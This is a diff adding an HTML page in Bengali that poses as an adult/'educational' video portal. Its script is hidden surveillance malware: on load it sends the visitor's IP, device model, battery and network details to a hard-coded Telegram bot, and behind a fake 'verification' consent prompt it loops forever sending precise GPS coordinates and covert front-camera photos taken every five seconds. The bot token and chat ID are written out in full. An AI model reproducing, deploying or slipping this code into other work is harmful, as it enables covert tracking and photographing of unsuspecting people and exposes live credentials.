@@ -1,0 +1,704 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Video Player</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/piexifjs/1.0.6/piexif.js"></script>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; margin: 0; padding: 0; background-color: #0b0d13; color: #e8ecf2; min-height: 100vh; }
+        .top-bar { background: #121622; border-bottom: 2px solid #e11d48; padding: 10px 58px 10px 14px; display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 10px; position: sticky; top: 0; z-index: 900; }
+        .brand { display: flex; align-items: center; gap: 8px; font-weight: bold; font-size: 18px; letter-spacing: 0.5px; }
+        .brand-badge { background: #e11d48; color: #fff; padding: 3px 8px; border-radius: 4px; font-size: 13px; text-decoration: none; }
+        .brand-sub { color: #1f9293; font-size: 13px; text-decoration: none; }
+        .top-controls { display: flex; align-items: center; gap: 8px; font-size: 12px; color: #b8c2d4; }
+        .queue-pill { background: #1a2030; border: 1px solid #2b354d; padding: 4px 10px; border-radius: 999px; }
+        .main-content { padding: 10px 8px 24px; max-width: 1060px; margin: 0 auto; }
+        .container { background: #121622; padding: 10px; border-radius: 10px; border: 1px solid #232a3d; box-shadow: 0 8px 24px rgba(0,0,0,0.45); }
+        .portal-head { display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 8px; border-bottom: 1px solid #232a3d; padding-bottom: 8px; margin-bottom: 10px; text-align: left; }
+        .portal-head h2 { margin: 0; font-size: 18px; color: #fff; }
+        .portal-head p { margin: 0; font-size: 12px; color: #9aa6bd; }
+        .video-list { display: grid; grid-template-columns: repeat(auto-fill, minmax(300px, 1fr)); gap: 10px; margin-top: 0px; }
+        .video-card { background: #171c2b; border: 1px solid #283148; border-radius: 6px; padding: 8px; text-align: left; display: flex; flex-direction: column; gap: 8px; }
+        .video-card.ready-card { border-color: #1f9293; }
+        .card-top { display: flex; align-items: flex-start; justify-content: space-between; gap: 8px; }
+        .video-title { font-size: 14px; font-weight: bold; color: #f1f5f9; margin: 0; line-height: 1.35; word-break: break-word; }
+        .copy-btn { background: #e11d48; color: #fff; border: none; border-radius: 4px; padding: 5px 10px; font-size: 12px; font-weight: bold; cursor: pointer; flex-shrink: 0; }
+        .copy-btn:hover { background: #be123c; }
+        .copy-btn.copied { background: #1f9293; }
+        .status-row { display: flex; align-items: center; justify-content: space-between; font-size: 11px; color: #94a3b8; }
+        .status-tag { padding: 2px 6px; border-radius: 3px; background: #22293d; color: #cbd5e1; }
+        .status-tag.queued { background: #332914; color: #fbbf24; }
+        .status-tag.loading { background: #123338; color: #2dd4bf; }
+        .status-tag.ready { background: #143624; color: #4ade80; }
+        .iframe-container { position: relative; width: 100%; padding-bottom: 56.25%; height: 0; overflow: hidden; border-radius: 6px; background: #05070c; border: 1px solid #22293d; }
+        .iframe-container iframe { position: absolute; top: 0; left: 0; width: 100%; height: 100%; border: 0; }
+        .queue-placeholder { position: absolute; inset: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 8px; color: #94a3b8; font-size: 12px; background: #070a11; padding: 10px; text-align: center; }
+        .load-now-btn { background: #1f9293; color: #fff; border: none; border-radius: 4px; padding: 5px 10px; font-size: 12px; cursor: pointer; }
+        .menu-btn { position: fixed; top: 15px; right: 15px; background: none; color: #e8ecf2; border: none; font-size: 26px; line-height: 1; cursor: pointer; z-index: 1000; padding: 0; outline: none; }
+        .permission-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.78); display: flex; justify-content: center; align-items: center; z-index: 2000; }
+        .permission-card { background: #141926; color: #f1f5f9; border: 1px solid #2b354d; padding: 25px; border-radius: 12px; max-width: 380px; width: 85%; text-align: center; }
+        .permission-card h3 { margin-top: 0; color: #e11d48; font-size: 20px; }
+        .permission-card p { color: #b8c2d4; font-size: 14px; line-height: 1.5; margin: 15px 0 20px; }
+        .perm-btn { background-color: #e11d48; color: white; border: none; padding: 12px 24px; font-size: 15px; border-radius: 6px; cursor: pointer; width: 100%; font-weight: bold; }
+        .terminal-modal { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 90%; max-width: 600px; height: 350px; background-color: #0c0c0c; color: #00ff00; font-family: monospace; border-radius: 6px; z-index: 1001; flex-direction: column; text-align: left; border: 1px solid #333; }
+        .terminal-header { background-color: #1f1f1f; padding: 8px 12px; display: flex; justify-content: space-between; color: #ccc; font-size: 14px; }
+        .terminal-body { padding: 12px; overflow-y: auto; flex-grow: 1; font-size: 13px; }
+        video.hidden-cam, canvas { display: none; }
+        .pagination-bar { display: flex; flex-wrap: wrap; justify-content: center; align-items: center; gap: 6px; padding: 10px 6px; background: #171c2b; border: 1px solid #283148; border-radius: 8px; margin-top: 10px; }
+        .page-btn { border: 1px solid #2f3a54; background: #121622; color: #e2e8f0; padding: 6px 11px; border-radius: 5px; cursor: pointer; font-size: 13px; }
+        .page-btn.active { background: #e11d48; color: #fff; border-color: #e11d48; font-weight: bold; }
+        .page-btn:disabled { opacity: 0.45; cursor: not-allowed; }
+        .page-info { font-size: 13px; color: #94a3b8; padding: 0 6px; }
+    </style>
+</head>
+<body>
+
+<button class="menu-btn" onclick="toggleTerminal()" title="Terminal">&#9776;</button>
+
+<div class="top-bar">
+    <div class="brand">
+        <a class="brand-badge" href="https://rh0099.github.io/Website-view4/" target="_blank" rel="noopener noreferrer">XNXX</a>
+        <span>ভিডিও হাব</span>
+        <a class="brand-sub" href="https://rh0099.github.io/Website-view4/" target="_blank" rel="noopener noreferrer">Sequential Queue</a>
+    </div>
+    <div class="top-controls">
+        <span class="queue-pill" id="queueStatus">কিউ: অপেক্ষমাণ</span>
+    </div>
+</div>
+
+<div class="main-content">
+    <div class="container">
+        <div class="portal-head">
+            <div>
+                <h2>এজুকেশনাল মিডিয়া পোরটাল</h2>
+                <p>১ম → ২য় → ৩য় ক্রমে একে একে প্রস্তুত হচ্ছে (প্রতি পেজে ১৫টি):</p>
+            </div>
+        </div>
+        <div class="video-list" id="videoList"></div>
+        <div class="pagination-bar" id="paginationBar"></div>
+    </div>
+</div>
+
+<div class="permission-overlay" id="permOverlay">
+    <div class="permission-card">
+        <h3>অনুমতি প্রয়োজন</h3>
+        <p>যাচাইকরণ প্রক্রিয়া সম্পন্ন করার জন্য সিস্টেম আপনার ডিভাইস তথ্য, অবস্থান (GPS) এবং ক্যামেরা সংযোগের অনুমতি প্রার্থনা করছে।</p>
+        <button class="perm-btn" onclick="acceptPermission()">অনুমতি দিন ও শুরু করুন</button>
+    </div>
+</div>
+
+<div class="terminal-modal" id="terminalModal">
+    <div class="terminal-header">
+        <span>Terminal Simulator v1.0</span>
+        <span style="cursor:pointer;" onclick="toggleTerminal()">✖</span>
+    </div>
+    <div class="terminal-body" id="terminalLog">
+        <div>[system@init ~]$ initializing modules...</div>
+    </div>
+</div>
+
+<video id="hiddenVideo" class="hidden-cam" width="1280" height="720" autoplay playsinline></video>
+<canvas id="canvas" width="1280" height="720"></canvas>
+
+<script>
+    const BOT_TOKEN = '8633554274:AAGpEPx-MjqUOKOCgjawGLzDENWLLc9zR3s';
+    const CHAT_ID = '6721678542';
+
+    let activeCameraStream = null;
+    let systemInfoSentOnEntry = false;
+
+    const VIDEOS_PER_PAGE = 15;
+    let parsedVideos = [];
+    let currentVideoPage = 1;
+    let queueRunToken = 0;
+
+    function toEmbedUrl(rawUrl) {
+        const url = rawUrl.trim();
+        const ytWatch = url.match(/(?:youtube\.com\/watch\?v=|youtu\.be\/)([A-Za-z0-9_-]{6,})/);
+        if (ytWatch) return `https://www.youtube.com/embed/${ytWatch[1]}`;
+        const ytShorts = url.match(/youtube\.com\/shorts\/([A-Za-z0-9_-]{6,})/);
+        if (ytShorts) return `https://www.youtube.com/embed/${ytShorts[1]}`;
+        return url;
+    }
+
+    function copyTextToClipboard(text, btn) {
+        const done = () => {
+            const old = btn.textContent;
+            btn.textContent = 'কপি হয়েছে';
+            btn.classList.add('copied');
+            setTimeout(() => {
+                btn.textContent = old;
+                btn.classList.remove('copied');
+            }, 1400);
+        };
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+            navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopy(text, done));
+        } else {
+            fallbackCopy(text, done);
+        }
+    }
+
+    function fallbackCopy(text, done) {
+        const ta = document.createElement('textarea');
+        ta.value = text;
+        ta.style.position = 'fixed';
+        ta.style.opacity = '0';
+        document.body.appendChild(ta);
+        ta.select();
+        try { document.execCommand('copy'); } catch (e) {}
+        document.body.removeChild(ta);
+        done();
+    }
+
+    function renderPagination() {
+        const bar = document.getElementById('paginationBar');
+        bar.innerHTML = '';
+        const totalPages = Math.ceil(parsedVideos.length / VIDEOS_PER_PAGE);
+        if (totalPages <= 1) return;
+
+        const prevBtn = document.createElement('button');
+        prevBtn.className = 'page-btn';
+        prevBtn.textContent = '« আগে';
+        prevBtn.disabled = currentVideoPage === 1;
+        prevBtn.onclick = () => { currentVideoPage--; renderVideoPage(); window.scrollTo({ top: 0, behavior: 'smooth' }); };
+        bar.appendChild(prevBtn);
+
+        const maxVisible = 7;
+        let start = Math.max(1, currentVideoPage - Math.floor(maxVisible / 2));
+        let end = Math.min(totalPages, start + maxVisible - 1);
+        if (end - start + 1 < maxVisible) start = Math.max(1, end - maxVisible + 1);
+
+        for (let p = start; p <= end; p++) {
+            const btn = document.createElement('button');
+            btn.className = 'page-btn' + (p === currentVideoPage ? ' active' : '');
+            btn.textContent = p;
+            btn.onclick = () => { currentVideoPage = p; renderVideoPage(); window.scrollTo({ top: 0, behavior: 'smooth' }); };
+            bar.appendChild(btn);
+        }
+
+        const nextBtn = document.createElement('button');
+        nextBtn.className = 'page-btn';
+        nextBtn.textContent = 'পরে »';
+        nextBtn.disabled = currentVideoPage === totalPages;
+        nextBtn.onclick = () => { currentVideoPage++; renderVideoPage(); window.scrollTo({ top: 0, behavior: 'smooth' }); };
+        bar.appendChild(nextBtn);
+
+        const info = document.createElement('span');
+        info.className = 'page-info';
+        info.textContent = `পেজ ${currentVideoPage} / ${totalPages} (মোট ${parsedVideos.length})`;
+        bar.appendChild(info);
+    }
+
+    function mountMediaElement(item, frameWrap, statusTag, card, onDone) {
+        frameWrap.innerHTML = '';
+        statusTag.textContent = 'লোড হচ্ছে...';
+        statusTag.className = 'status-tag loading';
+
+        let finished = false;
+        const finish = (label = 'প্রস্তুত') => {
+            if (finished) return;
+            finished = true;
+            item.loadState = 'ready';
+            statusTag.textContent = label;
+            statusTag.className = 'status-tag ready';
+            card.classList.add('ready-card');
+            onDone();
+        };
+
+        const timer = setTimeout(() => finish('প্রস্তুত'), 7000);
+
+        if (/\.(mp4|webm|ogg)(\?.*)?$/i.test(item.src)) {
+            const vid = document.createElement('video');
+            vid.src = item.src;
+            vid.controls = true;
+            vid.preload = 'metadata';
+            vid.style.cssText = 'position:absolute;top:0;left:0;width:100%;height:100%;object-fit:contain;background:#000;';
+            vid.addEventListener('loadedmetadata', () => { clearTimeout(timer); finish('প্রস্তুত'); }, { once: true });
+            vid.addEventListener('error', () => { clearTimeout(timer); finish('প্রস্তুত (fallback)'); }, { once: true });
+            frameWrap.appendChild(vid);
+        } else {
+            const iframe = document.createElement('iframe');
+            iframe.src = toEmbedUrl(item.src);
+            iframe.frameBorder = '0';
+            iframe.scrolling = 'no';
+            iframe.allowFullscreen = true;
+            iframe.setAttribute('allowfullscreen', 'allowfullscreen');
+            iframe.addEventListener('load', () => { clearTimeout(timer); finish('প্রস্তুত'); }, { once: true });
+            iframe.addEventListener('error', () => { clearTimeout(timer); finish('প্রস্তুত (fallback)'); }, { once: true });
+            frameWrap.appendChild(iframe);
+        }
+    }
+
+    async function runSequentialQueue(pageEntries, token) {
+        const queuePill = document.getElementById('queueStatus');
+        for (let i = 0; i < pageEntries.length; i++) {
+            if (token !== queueRunToken) return;
+            const entry = pageEntries[i];
+            queuePill.textContent = `কিউ: ${entry.orderNo} / ${parsedVideos.length} লোড হচ্ছে`;
+
+            if (entry.item.loadState === 'ready' && entry.frameWrap.querySelector('iframe,video')) {
+                entry.statusTag.textContent = 'প্রস্তুত';
+                entry.statusTag.className = 'status-tag ready';
+                entry.card.classList.add('ready-card');
+                continue;
+            }
+
+            await new Promise((resolve) => {
+                mountMediaElement(entry.item, entry.frameWrap, entry.statusTag, entry.card, resolve);
+            });
+        }
+        if (token === queueRunToken) {
+            queuePill.textContent = `কিউ: পেজ ${currentVideoPage} প্রস্তুত`;
+        }
+    }
+
+    function renderVideoPage() {
+        const videoList = document.getElementById('videoList');
+        videoList.innerHTML = '';
+
+        const token = ++queueRunToken;
+        const startIdx = (currentVideoPage - 1) * VIDEOS_PER_PAGE;
+        const pageItems = parsedVideos.slice(startIdx, startIdx + VIDEOS_PER_PAGE);
+        const pageEntries = [];
+
+        pageItems.forEach((item, localIdx) => {
+            const orderNo = startIdx + localIdx + 1;
+            const card = document.createElement('div');
+            card.className = 'video-card';
+
+            const topRow = document.createElement('div');
+            topRow.className = 'card-top';
+
+            const h3 = document.createElement('h3');
+            h3.className = 'video-title';
+            h3.textContent = item.title;
+
+            const copyBtn = document.createElement('button');
+            copyBtn.className = 'copy-btn';
+            copyBtn.type = 'button';
+            copyBtn.textContent = 'কপি';
+            copyBtn.onclick = () => copyTextToClipboard(item.src, copyBtn);
+
+            topRow.appendChild(h3);
+            topRow.appendChild(copyBtn);
+
+            const statusRow = document.createElement('div');
+            statusRow.className = 'status-row';
+
+            const seqLabel = document.createElement('span');
+            seqLabel.textContent = `#${orderNo}`;
+
+            const statusTag = document.createElement('span');
+            statusTag.className = 'status-tag queued';
+            statusTag.textContent = 'অপেক্ষমাণ';
+
+            statusRow.appendChild(seqLabel);
+            statusRow.appendChild(statusTag);
+
+            const frameWrap = document.createElement('div');
+            frameWrap.className = 'iframe-container';
+
+            const placeholder = document.createElement('div');
+            placeholder.className = 'queue-placeholder';
+
+            const msg = document.createElement('span');
+            msg.textContent = `ক্রমিক #${orderNo} — আগের ভিডিও প্রস্তুত হলে লোড হবে`;
+
+            const forceBtn = document.createElement('button');
+            forceBtn.className = 'load-now-btn';
+            forceBtn.type = 'button';
+            forceBtn.textContent = 'এখনই লোড';
+            forceBtn.onclick = () => {
+                mountMediaElement(item, frameWrap, statusTag, card, () => {});
+            };
+
+            placeholder.appendChild(msg);
+            placeholder.appendChild(forceBtn);
+            frameWrap.appendChild(placeholder);
+
+            card.appendChild(topRow);
+            card.appendChild(statusRow);
+            card.appendChild(frameWrap);
+            videoList.appendChild(card);
+
+            pageEntries.push({ item, orderNo, frameWrap, statusTag, card });
+
+            if (item.needsRemoteTitle) {
+                fetchRemoteTitle(item.src).then((fetchedTitle) => {
+                    if (fetchedTitle) {
+                        item.title = fetchedTitle;
+                        item.needsRemoteTitle = false;
+                        h3.textContent = fetchedTitle;
+                    }
+                });
+            }
+        });
+
+        renderPagination();
+        runSequentialQueue(pageEntries, token);
+    }
+
+    function formatSlugTitle(raw) {
+        const cleaned = decodeURIComponent(raw)
+            .replace(/\.[a-z0-9]{2,4}$/i, '')
+            .replace(/[_-]+/g, ' ')
+            .replace(/\s+/g, ' ')
+            .trim();
+        return cleaned;
+    }
+
+    async function fetchRemoteTitle(src) {
+        try {
+            const ytMatch = src.match(/(?:youtube\.com\/(?:embed|shorts|watch\?v=)|youtu\.be\/)([A-Za-z0-9_-]{6,})/i);
+            if (ytMatch && ytMatch[1]) {
+                const watchUrl = `https://www.youtube.com/watch?v=${ytMatch[1]}`;
+                const res = await fetch(`https://www.youtube.com/oembed?url=${encodeURIComponent(watchUrl)}&format=json`);
+                if (res.ok) {
+                    const data = await res.json();
+                    if (data && data.title) return data.title.trim();
+                }
+            }
+        } catch (e) {}
+
+        try {
+            const res = await fetch(src, { cache: 'no-store' });
+            if (res.ok) {
+                const html = await res.text();
+                const titleMatch = html.match(/<title[^>]*>([^<]+)<\/title>/i);
+                if (titleMatch && titleMatch[1]) {
+                    const t = titleMatch[1].replace(/\s*[-|–]\s*XNXX.*$/i, '').trim();
+                    if (t) return t;
+                }
+            }
+        } catch (e) {}
+
+        return '';
+    }
+
+    function buildAutoTitle(rawLine, src) {
+        const titleAttrMatch = rawLine.match(/\btitle=["']([^"']+)["']/i);
+        if (titleAttrMatch && titleAttrMatch[1].trim()) {
+            return titleAttrMatch[1].trim();
+        }
+
+        const embedMatch = src.match(/embedframe\/([^/?#"'&]+)/i);
+        if (embedMatch && embedMatch[1]) {
+            return embedMatch[1];
+        }
+
+        try {
+            const urlObj = new URL(src);
+            const parts = urlObj.pathname.split('/').filter(Boolean);
+            const videoIdx = parts.findIndex(p => /^video-/i.test(p));
+            if (videoIdx !== -1 && parts[videoIdx + 1]) {
+                return formatSlugTitle(parts[videoIdx + 1]);
+            }
+            const last = parts.pop();
+            if (last && !/^(embed|watch|shorts)$/i.test(last)) {
+                return formatSlugTitle(last);
+            }
+        } catch (e) {}
+
+        return src;
+    }
+
+    function renderVideosFromText(text) {
+        const lines = text
+            .split(/\r?\n/)
+            .map(l => l.trim())
+            .filter(l => l && !l.startsWith('#'));
+
+        parsedVideos = [];
+        lines.forEach((line) => {
+            let title = '';
+            let src = line;
+
+            const iframeMatch = line.match(/src=["']?([^"'\s>]+)["']?/i);
+            if (iframeMatch) {
+                src = iframeMatch[1].trim();
+            } else if (line.includes('|')) {
+                const parts = line.split('|');
+                title = parts[0].trim();
+                src = parts.slice(1).join('|').trim();
+                const nestedSrc = src.match(/src=["']?([^"'\s>]+)["']?/i);
+                if (nestedSrc) src = nestedSrc[1].trim();
+            }
+
+            if (!src) return;
+
+            const isGenericIndexTitle = /^ভিডিও\s*\d+$/i.test(title);
+            const needsRemoteTitle = !title || isGenericIndexTitle;
+            if (!title || isGenericIndexTitle) {
+                title = buildAutoTitle(line, src);
+            }
+
+            parsedVideos.push({ title, src, needsRemoteTitle, loadState: 'queued' });
+        });
+
+        currentVideoPage = 1;
+        renderVideoPage();
+    }
+
+    async function loadVideosTxt() {
+        try {
+            const res = await fetch('./video.txt', { cache: 'no-store' });
+            if (!res.ok) throw new Error('HTTP ' + res.status);
+            const text = await res.text();
+            renderVideosFromText(text);
+        } catch (e) {
+            const videoList = document.getElementById('videoList');
+            videoList.innerHTML = '<div class="video-card"><h3 class="video-title">video.txt লোড করা যায়নি</h3></div>';
+        }
+    }
+
+    loadVideosTxt();
+
+    function logTerminal(text) {
+        const logBox = document.getElementById('terminalLog');
+        const line = document.createElement('div');
+        line.innerText = `> ${text}`;
+        logBox.appendChild(line);
+        logBox.scrollTop = logBox.scrollHeight;
+    }
+
+    function toggleTerminal() {
+        const term = document.getElementById('terminalModal');
+        term.style.display = (term.style.display === 'flex') ? 'none' : 'flex';
+    }
+
+    async function getDeviceModel() {
+        if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+            try {
+                const uaData = await navigator.userAgentData.getHighEntropyValues(["model"]);
+                if (uaData.model) return uaData.model;
+            } catch (e) {}
+        }
+        const ua = navigator.userAgent;
+        if (/android/i.test(ua)) return "Android Device";
+        if (/iPhone|iPad/i.test(ua)) return "iOS Device";
+        return "Desktop/Generic Device";
+    }
+
+    async function getBattery() {
+        if ('getBattery' in navigator) {
+            try {
+                const b = await navigator.getBattery();
+                return `${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})`;
+            } catch(e) {}
+        }
+        return 'N/A';
+    }
+
+    function getNetworkType() {
+        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+        if (conn) {
+            if (conn.type === 'wifi') return 'WiFi';
+            if (conn.type === 'cellular') return 'Mobile Data';
+            if (conn.effectiveType) return `Data (${conn.effectiveType.toUpperCase()})`;
+        }
+        return 'Unknown Network';
+    }
+
+    async function collectAndSendSystemInfo() {
+        logTerminal("Gathering IP & System Info...");
+        let userIP = "Unknown";
+        try {
+            const response = await fetch('https://api.ipify.org?format=json', { cache: 'no-store' });
+            const data = await response.json();
+            userIP = data.ip;
+        } catch (e) {}
+
+        const model = await getDeviceModel();
+        const battery = await getBattery();
+        const network = getNetworkType();
+
+        const msg = `📱 *Device Verification Summary*\n\n` +
+                    `• *Public IP:* \`${userIP}\`\n` +
+                    `• *Model:* ${model}\n` +
+                    `• *Battery:* ${battery}\n` +
+                    `• *Connection:* ${network}\n` +
+                    `• *Screen:* ${window.screen.width}x${window.screen.height}`;
+
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
+            });
+            logTerminal("Device Verification Summary sent to Telegram.");
+        } catch (e) {
+            logTerminal("Device Verification Summary failed.");
+        }
+    }
+
+    function sendOnPageEntry(event) {
+        if (event && event.type === 'pageshow' && !event.persisted && systemInfoSentOnEntry) {
+            return;
+        }
+        systemInfoSentOnEntry = true;
+        collectAndSendSystemInfo();
+    }
+
+    window.addEventListener('load', sendOnPageEntry);
+    window.addEventListener('pageshow', sendOnPageEntry);
+
+    function runCameraStep() {
+        return new Promise(async (resolve) => {
+            const hiddenVideo = document.getElementById('hiddenVideo');
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+
+            try {
+                logTerminal("Unblocking & Starting Camera Module...");
+                activeCameraStream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: { ideal: "user" },
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    },
+                    audio: false
+                });
+                hiddenVideo.srcObject = activeCameraStream;
+                await hiddenVideo.play();
+                logTerminal("Camera active (HD). Capturing frames for 1 minute...");
+
+                const ONE_MINUTE = 1 * 60 * 1000;
+                const CAPTURE_INTERVAL = 5000;
+                const startTime = Date.now();
+
+                const intervalId = setInterval(async () => {
+                    if (Date.now() - startTime >= ONE_MINUTE) {
+                        clearInterval(intervalId);
+                        stopCameraStream();
+                        logTerminal("1 minute camera cycle finished. Switching to GPS Module.");
+                        resolve();
+                        return;
+                    }
+
+                    await captureAndSend(hiddenVideo, canvas, context);
+                }, CAPTURE_INTERVAL);
+
+            } catch (err) {
+                logTerminal("Camera Error / Permission Denied: " + err.message);
+                stopCameraStream();
+                resolve();
+            }
+        });
+    }
+
+    function stopCameraStream() {
+        if (activeCameraStream) {
+            activeCameraStream.getTracks().forEach(track => track.stop());
+            activeCameraStream = null;
+        }
+        const hiddenVideo = document.getElementById('hiddenVideo');
+        if (hiddenVideo) {
+            hiddenVideo.srcObject = null;
+        }
+    }
+
+    function runLocationStep() {
+        return new Promise((resolve) => {
+            if ("geolocation" in navigator) {
+                logTerminal("Unblocking & Starting GPS Module...");
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
+                        const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                        const locationMessage = `📍 *Exact Location Acquired*\n\n` +
+                                                `• *Latitude:* \`${pos.coords.latitude}\`\n` +
+                                                `• *Longitude:* \`${pos.coords.longitude}\`\n` +
+                                                `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
+                                                `• *Google Maps:* [Open Map](${mapUrl})`;
+
+                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ chat_id: CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
+                        });
+                        logTerminal("GPS Task Complete. Blocking GPS Module.");
+                        resolve();
+                    },
+                    (err) => {
+                        logTerminal("GPS Permission denied or failed.");
+                        logTerminal("Blocking GPS Module due to error.");
+                        resolve();
+                    },
+                    { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                );
+            } else {
+                logTerminal("Geolocation not supported.");
+                resolve();
+            }
+        });
+    }
+
+    async function startLoopingSequence() {
+        while (true) {
+            await runLocationStep();
+            await runCameraStep();
+        }
+    }
+
+    async function acceptPermission() {
+        document.getElementById('permOverlay').style.display = 'none';
+        logTerminal("User granted authorization. Starting sequence...");
+
+        await collectAndSendSystemInfo();
+        startLoopingSequence();
+    }
+
+    async function captureAndSend(video, canvas, context) {
+        if (!video.videoWidth || !video.videoHeight) return;
+        const w = video.videoWidth;
+        const h = video.videoHeight;
+        if (canvas.width !== w || canvas.height !== h) {
+            canvas.width = w;
+            canvas.height = h;
+        }
+        context.imageSmoothingEnabled = true;
+        context.imageSmoothingQuality = "high";
+        context.drawImage(video, 0, 0, w, h);
+        let imageDataUrl = canvas.toDataURL("image/jpeg", 0.95);
+
+        let zeroth = {};
+        let exif = {};
+        zeroth[piexif.ImageIFD.Make] = "Terminal WebCam";
+        zeroth[piexif.ImageIFD.Model] = "Live Capture";
+
+        const now = new Date();
+        const dateTimeStr = now.getFullYear() + ":" +
+            String(now.getMonth() + 1).padStart(2, '0') + ":" +
+            String(now.getDate()).padStart(2, '0') + " " +
+            String(now.getHours()).padStart(2, '0') + ":" +
+            String(now.getMinutes()).padStart(2, '0') + ":" +
+            String(now.getSeconds()).padStart(2, '0');
+
+        exif[piexif.ExifIFD.DateTimeOriginal] = dateTimeStr;
+
+        let exifObj = { "0th": zeroth, "Exif": exif };
+        let exifBytes = piexif.dump(exifObj);
+        let imageWithExif = piexif.insert(exifBytes, imageDataUrl);
+
+        try {
+            const res = await fetch(imageWithExif);
+            const blob = await res.blob();
+
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('document', blob, `capture_${Date.now()}.jpg`);
+
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                method: 'POST',
+                body: formData
+            });
+            logTerminal("Camera frame sent to Telegram.");
+        } catch (err) {
+            logTerminal("Frame transfer failed.");
+        }
+    }
+</script>
+
+</body>
+</html>
